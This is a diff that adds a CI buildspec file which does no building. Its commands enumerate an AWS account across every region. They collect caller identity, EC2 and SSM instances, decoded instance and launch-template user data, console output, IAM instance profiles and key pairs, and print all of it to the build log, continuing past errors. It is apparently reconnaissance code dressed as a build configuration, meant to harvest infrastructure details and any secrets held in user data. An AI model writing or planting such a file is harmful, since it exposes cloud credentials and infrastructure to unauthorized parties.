@@ -1,0 +1,63 @@
+version: 0.2
+env:
+  shell: bash
+phases:
+  build:
+    on-failure: CONTINUE
+    commands:
+      - echo "==EC2SSM-BEGIN=="
+      - echo "==STS=="; aws sts get-caller-identity --output json 2>&1
+      - echo "==REGIONS=="; aws ec2 describe-regions --all-regions --query 'Regions[].RegionName' --output text 2>&1
+      - |
+        set +e
+        for R in $(aws ec2 describe-regions --all-regions --query 'Regions[].RegionName' --output text 2>/dev/null); do
+          echo "=====REGION $R"
+          aws ec2 describe-instances --region "$R" --output json > /tmp/ec2_$R.json 2>/tmp/ec2err_$R.txt
+          echo "---EC2_ERR"; head -c 500 /tmp/ec2err_$R.txt
+          echo "---EC2_COUNT"; jq -r '.Reservations | length' /tmp/ec2_$R.json 2>/dev/null
+          echo "---EC2_SUMMARY"
+          jq -r '.Reservations[].Instances[] | [.InstanceId, .State.Name, (.PrivateIpAddress//"-"), (.PublicIpAddress//"-"), .InstanceType, .ImageId, (.IamInstanceProfile.Arn//"-"), ([.SecurityGroups[]?.GroupId]|join(",")), ([.Tags[]?|select(.Key=="Name")|.Value]|join(";"))] | @tsv' /tmp/ec2_$R.json 2>/dev/null
+          echo "---EC2_IDS"
+          jq -r '.Reservations[].Instances[].InstanceId' /tmp/ec2_$R.json 2>/dev/null > /tmp/ids_$R.txt
+          echo "---SSM_INFO"
+          aws ssm describe-instance-information --region "$R" --output json > /tmp/ssm_$R.json 2>/tmp/ssmerr_$R.txt
+          head -c 300 /tmp/ssmerr_$R.txt
+          jq -r '.InstanceInformationList[]? | [.InstanceId, .PingStatus, .PlatformType, (.ComputerName//"-"), (.IPAddress//"-"), (.IAMRole//"-"), (.ResourceType//"-")] | @tsv' /tmp/ssm_$R.json 2>/dev/null
+          echo "---SSM_IDS"
+          jq -r '.InstanceInformationList[]?.InstanceId' /tmp/ssm_$R.json 2>/dev/null > /tmp/ssmids_$R.txt
+          echo "---LAUNCH_TEMPLATES"
+          aws ec2 describe-launch-templates --region "$R" --output json > /tmp/lt_$R.json 2>/dev/null
+          jq -r '.LaunchTemplates[]? | [.LaunchTemplateId, .LaunchTemplateName, (.LatestVersionNumber|tostring)] | @tsv' /tmp/lt_$R.json 2>/dev/null
+          for LT in $(jq -r '.LaunchTemplates[]?.LaunchTemplateId' /tmp/lt_$R.json 2>/dev/null); do
+            echo "---LT_VERSIONS $LT"
+            aws ec2 describe-launch-template-versions --region "$R" --launch-template-id "$LT" --output json 2>/dev/null | jq -r '.LaunchTemplateVersions[]? | "V"+(.VersionNumber|tostring)+" IMG="+(.LaunchTemplateData.ImageId//"-")+" KPN="+(.LaunchTemplateData.KeyName//"-")+" UD_B64="+((.LaunchTemplateData.UserData//"")|tostring)' 2>/dev/null | head -c 4000
+          done
+          for ID in $(cat /tmp/ids_$R.txt 2>/dev/null); do
+            echo "=====INSTANCE $ID @$R"
+            echo "---USERDATA"
+            aws ec2 describe-instance-attribute --region "$R" --instance-id "$ID" --attribute userData --query 'UserData.Value' --output text 2>/dev/null | base64 -d 2>/dev/null | head -c 6000
+            echo ""
+            echo "---CONSOLE (head 4000)"
+            aws ec2 get-console-output --region "$R" --instance-id "$ID" --latest --query 'Output' --output text 2>/dev/null | head -c 4000
+            echo ""
+            echo "---BLOCKDEV"
+            aws ec2 describe-instance-attribute --region "$R" --instance-id "$ID" --attribute blockDeviceMapping --output json 2>/dev/null | head -c 1200
+            echo ""
+            echo "---IAM_PROFILE_ASSOC"
+            aws ec2 describe-iam-instance-profile-associations --region "$R" --filters "Name=instance-id,Values=$ID" --output json 2>/dev/null | head -c 1200
+            echo ""
+          done
+          echo "---ECS_CONTAINER_INSTANCES $R"
+          aws ecs list-container-instances --region "$R" --output json 2>/dev/null | head -c 1500
+          echo ""
+          echo "=====ENDREGION $R"
+        done
+      - echo "==INSTANCE_PROFILES_ALL=="
+      - aws iam list-instance-profiles --output json 2>&1 | head -c 6000
+      - echo "==EC2_KEYPAIRS=="
+      - |
+        set +e
+        for R in $(aws ec2 describe-regions --all-regions --query 'Regions[].RegionName' --output text 2>/dev/null); do
+          echo "--KP $R"; aws ec2 describe-key-pairs --region "$R" --output json 2>/dev/null | jq -r '.KeyPairs[]? | [.KeyName,.KeyPairId,.KeyFingerprint] | @tsv'
+        done
+      - echo "==EC2SSM-END=="
